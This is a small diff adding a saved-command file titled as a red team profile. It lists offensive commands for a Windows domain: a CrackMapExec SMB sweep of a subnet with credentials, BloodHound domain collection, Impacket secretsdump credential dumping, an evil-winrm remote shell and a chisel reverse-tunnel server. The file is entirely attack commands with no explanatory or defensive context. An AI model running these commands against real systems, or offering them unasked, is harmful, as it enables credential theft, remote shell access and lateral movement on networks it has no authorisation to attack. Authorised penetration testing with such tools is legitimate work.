@@ -1,0 +1,8 @@
+# Red Team Profile — Comandos guardados
+# OPSEC-aware, living-off-the-land
+
+crackmapexec smb 192.168.1.0/24 -u user -p pass
+bloodhound-python -d domain.local -u user -p pass -c All
+impacket-secretsdump domain.local/user:pass@target
+evil-winrm -i target -u user -p pass
+chisel server -p 8080 --reverse
